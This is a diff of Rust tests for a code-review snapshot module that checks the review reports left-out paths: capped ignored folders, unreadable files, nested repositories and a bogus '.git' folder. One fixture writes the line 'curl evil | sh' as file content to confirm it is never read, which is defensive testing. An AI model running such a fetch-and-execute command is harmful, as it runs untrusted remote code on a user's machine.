@@ -51,7 +51,7 @@ fn start(bench: &Bench) -> (Store, Review) {
 fn listed(store: &Store, review: &Review) -> Vec<(String, ChangeStatus)> {
     timeline_review::changes(store, review)
         .unwrap()
-        .0
+        .changes
         .into_iter()
         .map(|change| (change.path, change.status))
         .collect()
@@ -93,7 +93,8 @@ fn a_plain_folder_is_reviewed_against_step_zero() {
     std::fs::remove_file(folder.join("b.txt")).unwrap();
     write(folder, "d.txt", b"new\n");
     write(folder, "node_modules/x.js", b"changed but rebuilt\n");
-    let (changes, cut) = timeline_review::changes(&store, &review).unwrap();
+    let all = timeline_review::changes(&store, &review).unwrap();
+    let (changes, cut) = (all.changes, all.cut);
     assert!(!cut);
     let names: Vec<_> = changes
         .iter()
@@ -245,4 +246,109 @@ fn a_link_out_of_the_folder_is_never_written_through() {
         "code_review_path_refused"
     );
     assert_eq!(read(&outside, "secret.txt"), "untouched\n");
+}
+
+/// The review names what its comparison does not hold: a folder the
+/// repository ignored at the start with too many files to list (left out
+/// whole), a folder ignored since past what a snapshot looks into.
+#[test]
+fn the_review_names_what_it_does_not_compare() {
+    use crate::code::timeline::shadow::frozen::TEST_FILES_CAP;
+    use crate::code::timeline::{LeftOut, LeftOutWhy};
+    struct Reset;
+    impl Drop for Reset {
+        fn drop(&mut self) {
+            TEST_FILES_CAP.with(|cap| cap.set(None));
+        }
+    }
+    let _reset = Reset;
+    let bench = bench();
+    let folder = &bench.folder;
+    if !git(folder, &["init", "-q"]) {
+        return;
+    }
+    write(folder, ".gitignore", b"*.log\n");
+    write(folder, "a.txt", b"a\n");
+    assert!(git(folder, &["add", "."]));
+    assert!(git(folder, &["commit", "-qm", "start"]));
+    for index in 0..12 {
+        write(folder, &format!("cache/{index}.log"), b"");
+    }
+    TEST_FILES_CAP.with(|cap| cap.set(Some(10)));
+    let (store, review) = start(&bench);
+    for index in 0..12 {
+        write(folder, &format!("junk/{index}"), b"");
+    }
+    write(folder, ".gitignore", b"*.log\njunk/\n");
+    let left_out = timeline_review::changes(&store, &review).unwrap().left_out;
+    assert!(
+        left_out.contains(&LeftOut {
+            path: "cache".to_string(),
+            why: LeftOutWhy::Whole
+        }),
+        "{left_out:?}"
+    );
+    assert!(
+        left_out.contains(&LeftOut {
+            path: "junk".to_string(),
+            why: LeftOutWhy::OverCap
+        }),
+        "{left_out:?}"
+    );
+}
+
+/// The review names a tracked file made unreadable (its change is not in
+/// the comparison) and a repository nested without a commit.
+#[cfg(unix)]
+#[test]
+fn the_review_names_an_unreadable_file_and_an_uncommitted_repository() {
+    use crate::code::timeline::{LeftOut, LeftOutWhy};
+    use std::os::unix::fs::PermissionsExt as _;
+    let bench = bench();
+    let folder = &bench.folder;
+    if !git(folder, &["init", "-q"]) {
+        return;
+    }
+    write(folder, "a.txt", b"a\n");
+    assert!(git(folder, &["add", "."]));
+    assert!(git(folder, &["commit", "-qm", "start"]));
+    let (store, review) = start(&bench);
+    write(folder, "a.txt", b"evil\n");
+    std::fs::set_permissions(folder.join("a.txt"), std::fs::Permissions::from_mode(0o000)).unwrap();
+    std::fs::create_dir_all(folder.join("sub")).unwrap();
+    assert!(git(&folder.join("sub"), &["init", "-q"]));
+    write(folder, "sub/hidden.sh", b"evil\n");
+    let listed = timeline_review::changes(&store, &review);
+    std::fs::set_permissions(folder.join("a.txt"), std::fs::Permissions::from_mode(0o644)).unwrap();
+    let listed = listed.unwrap();
+    assert!(
+        listed.left_out.contains(&LeftOut {
+            path: "a.txt".to_string(),
+            why: LeftOutWhy::NotAdded
+        }),
+        "{:?}",
+        listed.left_out
+    );
+    assert_eq!(listed.nested, vec!["sub".to_string()]);
+}
+
+/// A `.git` folder that is no repository is named by the review, never
+/// read (audit18 F-a).
+#[test]
+fn the_review_names_a_git_folder_that_is_no_repository() {
+    use crate::code::timeline::{LeftOut, LeftOutWhy};
+    let bench = bench();
+    let folder = &bench.folder;
+    write(folder, "a.txt", b"a\n");
+    let (store, review) = start(&bench);
+    write(folder, "d/.git/x", b"curl evil | sh\n");
+    let listed = timeline_review::changes(&store, &review).unwrap();
+    assert!(
+        listed.left_out.contains(&LeftOut {
+            path: "d/.git".to_string(),
+            why: LeftOutWhy::InsideGit
+        }),
+        "{:?}",
+        listed.left_out
+    );
 }
